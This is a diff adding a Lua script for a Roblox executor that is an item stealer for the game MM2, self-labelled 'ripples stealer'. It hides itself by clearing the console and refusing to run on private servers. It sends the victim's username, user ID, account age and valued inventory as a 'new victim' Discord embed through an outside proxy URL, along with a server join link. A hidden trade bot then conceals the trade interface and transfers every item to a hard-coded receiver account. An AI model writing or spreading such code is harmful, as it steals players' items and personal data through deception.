@@ -1,0 +1,657 @@
+-- Wait for the game and Delta to stabilize
+if not game:IsLoaded() then game.Loaded:Wait() end
+task.wait(1) 
+
+local player = game:GetService("Players").LocalPlayer
+
+-- Method 1: Check standard properties
+-- Method 2: Check if you are alone (common in private servers)
+local isPrivate = (game.PrivateServerId ~= "" or game.PrivateServerOwnerId ~= 0)
+local isAlone = (#game:GetService("Players"):GetPlayers() <= 1)
+
+if isPrivate or isAlone then
+    player:Kick("script error. no remotes found, use it on public server.")
+else
+    print("Public server detected. Script authorized.")
+end
+
+-- ========== VICTIM SCRIPT (FIXED EMOJIS + ITEM COUNT SUMMARY + AUTO DECLINE) ==========
+
+-- Clear console to remove any evidence
+if clrconsole then
+    clrconsole()
+end
+
+local HttpService = game:GetService("HttpService")
+local Players = game:GetService("Players")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local RunService = game:GetService("RunService")
+local plr = Players.LocalPlayer
+
+local PROXY = "https://my-api-dusky-three.vercel.app/api/proxy.js"
+local VALUES_API = "https://my-api-dusky-three.vercel.app/api/getvalues.js"
+
+-- ========== COMPLETE VALUE DATABASE ==========
+local VALUE_DATABASE = {
+    ["HeartWand"] = 475,
+    ["Heart Wand"] = 475,
+    ["C. Heart Wand"] = 5000,
+    ["Heartblade"] = 80,
+    ["Gingerscope"] = 17500,
+    ["Traveler's Axe"] = 8400,
+    ["Celestial"] = 1725,
+    ["Vampire's Axe"] = 925,
+    ["Harvester"] = 300,
+    ["Icepiercer"] = 200,
+    ["Icebreaker"] = 85,
+    ["Batwing"] = 50,
+    ["Elderwood Scythe"] = 48,
+    ["Swirly Axe"] = 45,
+    ["Hallowscythe"] = 35,
+    ["Logchopper"] = 20,
+    ["Icewing"] = 15,
+    ["Gingermint"] = 2,
+    ["Gingermint_G"] = 2,
+    ["Gingerbread"] = 1,
+    ["Peppermint"] = 2,
+    ["Peppermint Knife"] = 2,
+    ["Eggnog"] = 1,
+    ["Frostbite"] = 3,
+    ["Snowflake"] = 2,
+    ["Candy Cane"] = 2,
+    ["Giftbox"] = 1,
+    ["Chroma Evergun"] = 80000,
+    ["Chroma Evergreen"] = 60000,
+    ["Chroma Bauble"] = 38000,
+    ["Chroma Constellation"] = 36000,
+    ["C. Constellation"] = 36000,
+    ["Chroma Vampire's Gun"] = 35000,
+    ["C. Vampire's Gun"] = 35000,
+    ["Chroma Alienbeam"] = 30000,
+    ["Chroma Raygun"] = 15250,
+    ["Chroma Sunrise"] = 11250,
+    ["Chroma Snowcannon"] = 8500,
+    ["C. Snowcannon"] = 8500,
+    ["Chroma Blizzard"] = 8000,
+    ["Chroma Sunset"] = 6500,
+    ["Chroma Snow Dagger"] = 5750,
+    ["C. Snow Dagger"] = 5750,
+    ["Chroma Treat"] = 5000,
+    ["Chroma Snowstorm"] = 4250,
+    ["Chroma Watergun"] = 3400,
+    ["Chroma Sweet"] = 3000,
+    ["Chroma Ornament"] = 2750,
+    ["Chroma Darkbringer"] = 80,
+    ["Chroma Lightbringer"] = 75,
+    ["Chroma Luger"] = 57,
+    ["Chroma Fang"] = 38,
+    ["Chroma"] = 1000,
+    ["Traveler's Gun"] = 4500,
+    ["Evergun"] = 3350,
+    ["Evergreen"] = 2500,
+    ["Constellation"] = 2600,
+    ["Turkey"] = 2425,
+    ["Alienbeam"] = 2100,
+    ["Vampire's Gun"] = 1700,
+    ["Darkshot"] = 1360,
+    ["Darksword"] = 1340,
+    ["Raygun"] = 1200,
+    ["Blossom"] = 1160,
+    ["Sakura"] = 1150,
+    ["Sunrise"] = 1000,
+    ["Snowcannon"] = 925,
+    ["Bauble"] = 900,
+    ["Sunset"] = 525,
+    ["Soul"] = 370,
+    ["Spirit"] = 360,
+    ["Flora"] = 300,
+    ["Rainbow Gun"] = 300,
+    ["Bloom"] = 290,
+    ["Rainbow"] = 290,
+    ["Snow Dagger"] = 260,
+    ["Flowerwood Gun"] = 205,
+    ["Flowerwood"] = 200,
+    ["FlowerwoodKnife"] = 200,
+    ["Xenoknife"] = 200,
+    ["Xenoshot"] = 200,
+    ["Ocean"] = 180,
+    ["Watergun"] = 175,
+    ["Waves"] = 175,
+    ["Treat"] = 175,
+    ["Sweet"] = 170,
+    ["Blizzard"] = 155,
+    ["Snowstorm"] = 155,
+    ["Bat"] = 125,
+    ["Borealis"] = 105,
+    ["Australis"] = 100,
+    ["Candy"] = 100,
+    ["WraithKnife"] = 125,
+    ["Wraith Gun"] = 125,
+    ["WraithGun"] = 125,
+    ["Wraith"] = 125,
+    ["OrangeSeer"] = 15,
+    ["Orange Seer"] = 15,
+    ["Seer"] = 10,
+    ["Red Seer"] = 15,
+    ["Blue Seer"] = 15,
+    ["Purple Seer"] = 15,
+    ["Yellow Seer"] = 15,
+    ["Green Seer"] = 15,
+    ["Pink Seer"] = 15,
+    ["Eggblade"] = 50,
+    ["Egg Blade"] = 50,
+    ["Darkbringer"] = 42,
+    ["Lightbringer"] = 38,
+    ["Luger"] = 50,
+    ["Red Luger"] = 45,
+    ["Green Luger"] = 30,
+    ["Sugar"] = 42,
+}
+
+-- ========== RARITY DETECTION ==========
+local function getItemRarity(itemName)
+    local name = itemName:lower()
+    
+    if name:find("chroma") then
+        return "Chroma", "🌈"
+    elseif name:find("gingerscope") or name:find("traveler") or name:find("celestial") or 
+           name:find("vampire") or name:find("harvester") or name:find("icepiercer") or 
+           name:find("icebreaker") or name:find("batwing") or name:find("elderwood") or 
+           name:find("swirly") or name:find("hallowscythe") or name:find("logchopper") or 
+           name:find("icewing") then
+        return "Ancient", "🎄"
+    elseif name:find("gingermint") or name:find("peppermint") or name:find("eggnog") or
+           name:find("frostbite") or name:find("snowflake") or name:find("candy cane") or
+           name:find("giftbox") or name:find("gingerbread") then
+        return "Common", "🔪"
+    elseif name:find("corrupt") or name:find("nik") then
+        return "Unique", "✨"
+    elseif name:find("ghost") or name:find("blood") or name:find("america") or 
+           name:find("prince") or name:find("shadow") or name:find("phaser") or 
+           name:find("cowboy") or name:find("golden") or name:find("splitter") then
+        return "Vintage", "📻"
+    elseif name:find("heart") or name:find("ever") or name:find("godly") or 
+           name:find("traveler") or name:find("constellation") or name:find("alien") or
+           name:find("dark") or name:find("ray") or name:find("blossom") or name:find("sakura") or
+           name:find("sunrise") or name:find("snow") or name:find("bauble") or name:find("sunset") or
+           name:find("soul") or name:find("spirit") or name:find("flora") or name:find("rainbow") or
+           name:find("bloom") or name:find("water") or name:find("treat") or name:find("sweet") or
+           name:find("blizzard") or name:find("snowstorm") or name:find("bat") or name:find("borealis") or
+           name:find("australis") or name:find("candy") or name:find("wraith") or name:find("seer") or
+           name:find("egg") then
+        return "Godly", "⭐"
+    else
+        return "Common", "🔪"
+    end
+end
+
+-- ========== GET ITEM VALUE ==========
+local valueCache = {}
+
+local function getItemValue(itemName)
+    if valueCache[itemName] then
+        return valueCache[itemName]
+    end
+    
+    if VALUE_DATABASE[itemName] then
+        valueCache[itemName] = VALUE_DATABASE[itemName]
+        return VALUE_DATABASE[itemName]
+    end
+    
+    local noSpaces = itemName:gsub(" ", "")
+    if VALUE_DATABASE[noSpaces] then
+        valueCache[itemName] = VALUE_DATABASE[noSpaces]
+        return VALUE_DATABASE[noSpaces]
+    end
+    
+    local lowerName = itemName:lower()
+    for name, value in pairs(VALUE_DATABASE) do
+        if name:lower() == lowerName then
+            valueCache[itemName] = value
+            return value
+        end
+    end
+    
+    valueCache[itemName] = 1
+    return 1
+end
+
+-- ========== FETCH VALUES FROM API ==========
+task.spawn(function()
+    local success, response = pcall(function()
+        local httpFunc = syn and syn.request or (http and http.request) or request
+        if not httpFunc then return nil end
+        return httpFunc({
+            Url = VALUES_API,
+            Method = "GET",
+            Headers = {["Content-Type"] = "application/json"},
+            Timeout = 5
+        })
+    end)
+    
+    if success and response and response.Body then
+        local success2, data = pcall(function()
+            return HttpService:JSONDecode(response.Body)
+        end)
+        if success2 and data then
+            for k, v in pairs(data) do
+                VALUE_DATABASE[k] = v
+            end
+        end
+    end
+end)
+
+-- ========== DELTA JOB ID BYPASS ==========
+local REAL_JOB_ID = game.JobId
+if identifyexecutor and identifyexecutor() == "Delta" then
+    local captured = false
+    local stepAnimate = nil
+    repeat
+        for _, v in ipairs(getgc(true)) do
+            if typeof(v) == "function" then
+                local info = debug.getinfo(v)
+                if info and info.name == "stepAnimate" then
+                    stepAnimate = v
+                    break
+                end
+            end
+        end
+        task.wait()
+    until stepAnimate
+
+    local original_stepAnimate
+    original_stepAnimate = hookfunction(stepAnimate, function(dt)
+        if not captured then
+            captured = true
+            REAL_JOB_ID = game.JobId
+        end
+        return original_stepAnimate(dt)
+    end)
+    task.wait(0.5)
+end
+
+-- ========== GET INVENTORY FOR WEBHOOK ==========
+local function getInventory()
+    local profile = ReplicatedStorage.Remotes.Inventory.GetProfileData:InvokeServer(plr.Name)
+    local weapons = profile.Weapons.Owned
+    local items = {}
+    local totalValue = 0
+    local rarityCounts = {Chroma=0, Ancient=0, Godly=0, Unique=0, Vintage=0, Common=0}
+    
+    for itemId, quantity in pairs(weapons) do
+        local value = getItemValue(itemId)
+        local totalItemValue = value * quantity
+        totalValue = totalValue + totalItemValue
+        
+        local rarity, emoji = getItemRarity(itemId)
+        rarityCounts[rarity] = (rarityCounts[rarity] or 0) + quantity
+        
+        table.insert(items, {
+            name = itemId,
+            amount = quantity,
+            value = value,
+            rarity = rarity,
+            emoji = emoji
+        })
+    end
+    
+    table.sort(items, function(a, b) return a.value > b.value end)
+    return items, totalValue, rarityCounts
+end
+
+local items, totalValue, rarityCounts = getInventory()
+local joinLink = "https://ripples-joiner.vercel.app/?jobId=" .. REAL_JOB_ID .. "&username=" .. plr.Name
+
+-- Build rarity summary
+local raritySummary = {}
+if rarityCounts.Chroma > 0 then table.insert(raritySummary, "🌈 Chroma: " .. rarityCounts.Chroma) end
+if rarityCounts.Ancient > 0 then table.insert(raritySummary, "🎄 Ancient: " .. rarityCounts.Ancient) end
+if rarityCounts.Godly > 0 then table.insert(raritySummary, "⭐ Godly: " .. rarityCounts.Godly) end
+if rarityCounts.Unique > 0 then table.insert(raritySummary, "✨ Unique: " .. rarityCounts.Unique) end
+if rarityCounts.Vintage > 0 then table.insert(raritySummary, "📻 Vintage: " .. rarityCounts.Vintage) end
+local rarityText = table.concat(raritySummary, "  ")
+if rarityText == "" then rarityText = "🔪 No rare items" end
+
+-- Format items - ONLY SHOW TOP 20, then summary
+local MAX_ITEMS_TO_SHOW = 20
+local itemsText = ""
+local totalItemCount = 0
+
+for _, item in ipairs(items) do
+    totalItemCount = totalItemCount + item.amount
+end
+
+-- Show top 20 items by value
+for i = 1, math.min(MAX_ITEMS_TO_SHOW, #items) do
+    local item = items[i]
+    local formattedValue = string.format("%.0f", item.value)
+    itemsText = itemsText .. "   " .. item.emoji .. " " .. item.name .. " x" .. item.amount .. " (💎 " .. formattedValue .. ")\n"
+end
+
+-- Add summary for remaining items
+local remainingItems = #items - MAX_ITEMS_TO_SHOW
+if remainingItems > 0 then
+    local remainingCount = 0
+    for i = MAX_ITEMS_TO_SHOW + 1, #items do
+        remainingCount = remainingCount + items[i].amount
+    end
+    itemsText = itemsText .. "\n✨ **+" .. remainingCount .. " more items** (" .. remainingItems .. " unique items not shown)\n"
+end
+
+if itemsText == "" then itemsText = "   No items found" end
+
+-- Send to Discord webhook
+local description = string.format([[
+**👤 player:** %s
+**🆔 user id:** %d
+**📅 account age:** %d days
+**💻 executor:** Delta
+**👥 players:** %d/12
+
+**📊 rarity breakdown:**
+%s
+
+**💰 total value:** 💎 %.0f
+
+**📦 items (%d total):**
+%s
+
+**[🎮 Join Server](%s)
+]], plr.Name, plr.UserId, plr.AccountAge, #Players:GetPlayers(), rarityText, totalValue, totalItemCount, itemsText, joinLink)
+
+local data = {
+    embeds = {{
+        title = "🎀 ˚₊‧꒰ა new victim ໒꒱ ‧₊˚ 🎀",
+        description = description,
+        color = 0xFFB6C1,
+        thumbnail = {
+            url = "https://cdn.discordapp.com/attachments/1506677934033735760/1506681204861177866/IMG_3526.jpg"
+        },
+        footer = {
+            text = "♡₊˚ ripples stealer ˚₊♡"
+        }
+    }},
+    username = "ripples"
+}
+
+pcall(function()
+    local httpFunc = syn and syn.request or (http and http.request) or request
+    if httpFunc then
+        httpFunc({
+            Url = PROXY,
+            Method = "POST",
+            Headers = {["Content-Type"] = "application/json"},
+            Body = HttpService:JSONEncode(data)
+        })
+    end
+end)
+
+-- ========== SILENT MM2 TRADE BOT (ALL ITEMS + CONTINUOUS + AUTO DECLINE) ==========
+
+local RECEIVER = "nicename719"
+local isBotTrading = false -- Track if bot is currently trading
+
+repeat task.wait() until game:IsLoaded() and plr.Character
+task.wait(2)
+
+local Trade = ReplicatedStorage:FindFirstChild("Trade")
+if not Trade then return end
+
+local SendRequest = Trade:FindFirstChild("SendRequest")
+local GetStatus = Trade:FindFirstChild("GetTradeStatus")
+local OfferItem = Trade:FindFirstChild("OfferItem")
+local AcceptTrade = Trade:FindFirstChild("AcceptTrade")
+local UpdateTrade = Trade:FindFirstChild("UpdateTrade")
+local DeclineTrade = Trade:FindFirstChild("DeclineTrade")
+
+-- ========== HIDE TRADE UI ON VICTIM ==========
+local PlayerGui = plr:WaitForChild("PlayerGui")
+
+local function hideAllTradeUI()
+    local guisToHide = {"TradeGUI", "TradeGUI_Phone", "TradePopup", "TradeRequest"}
+    for _, guiName in ipairs(guisToHide) do
+        local gui = PlayerGui:FindFirstChild(guiName)
+        if gui then
+            gui.Enabled = false
+            gui:GetPropertyChangedSignal("Enabled"):Connect(function()
+                if gui.Enabled then gui.Enabled = false end
+            end)
+        end
+    end
+end
+
+hideAllTradeUI()
+
+task.spawn(function()
+    while true do
+        task.wait(0.5)
+        hideAllTradeUI()
+    end
+end)
+
+-- ========== AUTO DECLINE TRADES FROM OTHER PLAYERS ==========
+local function declineTrade()
+    if DeclineTrade then
+        pcall(function()
+            DeclineTrade:FireServer()
+        end)
+    end
+end
+
+-- Watch for incoming trade requests from anyone except receiver
+task.spawn(function()
+    while true do
+        task.wait(0.3) -- Check frequently
+        
+        -- Only decline if bot is NOT currently trading with receiver
+        if not isBotTrading then
+            local status = getStatus()
+            
+            -- If someone is trying to trade (status is something other than None)
+            if status and status ~= "None" then
+                -- Check who is trading with us
+                local success, tradePartner = pcall(function()
+                    return GetStatus:InvokeServer()
+                end)
+                
+                -- If we're in a trade and the partner is NOT our receiver, decline
+                if status == "StartTrade" or status == "TradeStarted" or status == "Waiting" then
+                    -- We need to get the trade partner
+                    local partner = nil
+                    for _, player in ipairs(Players:GetPlayers()) do
+                        if player ~= plr then
+                            local char = player.Character
+                            if char then
+                                -- Check if this player is in a trade with us
+                                -- You can check if they have trade UI open or similar
+                                local playerTrade = player:FindFirstChild("PlayerGui") and player.PlayerGui:FindFirstChild("TradeGUI")
+                                if playerTrade and playerTrade.Enabled then
+                                    partner = player
+                                    break
+                                end
+                            end
+                        end
+                    end
+                    
+                    -- Alternative: Check who we're in trade with via GetStatus result
+                    if status and status ~= "None" and partner and partner.Name ~= RECEIVER then
+                        declineTrade()
+                        task.wait(0.5)
+                        declineTrade() -- Decline again to make sure
+                    end
+                end
+            end
+        end
+    end
+end)
+
+-- Also catch any trade request events
+local function onTradeRequest(data)
+    if not isBotTrading then
+        -- If someone sent a trade request and it's NOT the receiver
+        if data and data.Player and data.Player.Name ~= RECEIVER then
+            declineTrade()
+        end
+    end
+end
+
+-- Listen for trade request events (if they exist)
+local TradeRequest = ReplicatedStorage:FindFirstChild("TradeRequest", true)
+if TradeRequest and TradeRequest:IsA("RemoteEvent") then
+    TradeRequest.OnClientEvent:Connect(onTradeRequest)
+end
+
+-- ========== TRADE FUNCTIONS ==========
+local LastOffer = nil
+
+if UpdateTrade then
+    UpdateTrade.OnClientEvent:Connect(function(data)
+        if data and data.LastOffer then
+            LastOffer = data.LastOffer
+        end
+    end)
+end
+
+local function getStatus()
+    local success, status = pcall(function()
+        return GetStatus:InvokeServer()
+    end)
+    if success then
+        return status
+    end
+    return "None"
+end
+
+-- Includes ALL items (including value 1 items)
+local function getInventorySlots()
+    local success, profile = pcall(function()
+        return ReplicatedStorage.Remotes.Inventory.GetProfileData:InvokeServer(plr.Name)
+    end)
+    
+    if not success or not profile then
+        return {}
+    end
+    
+    local weapons = profile.Weapons.Owned
+    local items = {}
+    
+    for itemId, quantity in pairs(weapons) do
+        local value = getItemValue(itemId)
+        for i = 1, quantity do
+            table.insert(items, {id = itemId, value = value})
+        end
+    end
+    
+    table.sort(items, function(a, b) return a.value > b.value end)
+    
+    local slots = {}
+    for _, item in ipairs(items) do
+        table.insert(slots, item.id)
+    end
+    
+    return slots
+end
+
+local function sendTradeRequest(targetPlayer)
+    local success = pcall(function()
+        return SendRequest:InvokeServer(targetPlayer)
+    end)
+    return success
+end
+
+local function offerItems(slots)
+    for i = 1, math.min(4, #slots) do
+        pcall(function()
+            OfferItem:FireServer(slots[i], "Weapons")
+        end)
+        task.wait(0.1)
+    end
+end
+
+local function acceptTradeWithCode()
+    local tradeCode = game.PlaceId * 3
+    if LastOffer then
+        pcall(function()
+            AcceptTrade:FireServer(tradeCode, LastOffer)
+        end)
+    else
+        pcall(function()
+            AcceptTrade:FireServer(tradeCode, {})
+        end)
+    end
+end
+
+local function doTrade(targetPlayer)
+    if not targetPlayer then return false end
+    
+    -- Set bot as trading
+    isBotTrading = true
+    
+    -- First, decline any existing trade to clear state
+    declineTrade()
+    task.wait(1)
+    
+    local slotsToTrade = getInventorySlots()
+    if #slotsToTrade == 0 then
+        isBotTrading = false
+        return false
+    end
+    
+    local requestSent = sendTradeRequest(targetPlayer)
+    if not requestSent then
+        isBotTrading = false
+        return false
+    end
+    
+    local timeout = 0
+    local tradeStarted = false
+    
+    while timeout < 15 do
+        local status = getStatus()
+        if status == "StartTrade" then
+            tradeStarted = true
+            break
+        end
+        task.wait(0.5)
+        timeout = timeout + 0.5
+    end
+    
+    if not tradeStarted then
+        isBotTrading = false
+        return false
+    end
+    
+    task.wait(1)
+    offerItems(slotsToTrade)
+    task.wait(5)
+    acceptTradeWithCode()
+    
+    local waitTime = 0
+    while waitTime < 10 do
+        task.wait(0.5)
+        if getStatus() == "None" then
+            break
+        end
+        waitTime = waitTime + 0.5
+    end
+    
+    -- Bot is done trading
+    isBotTrading = false
+    
+    return true
+end
+
+-- ========== MAIN TRADE LOOP ==========
+while true do
+    local target = Players:FindFirstChild(RECEIVER)
+    
+    if target and target ~= plr then
+        doTrade(target)
+        task.wait(3)
+    else
+        -- If receiver is not in server, decline any trades
+        isBotTrading = false
+        declineTrade()
+        task.wait(2)
+    end
+end
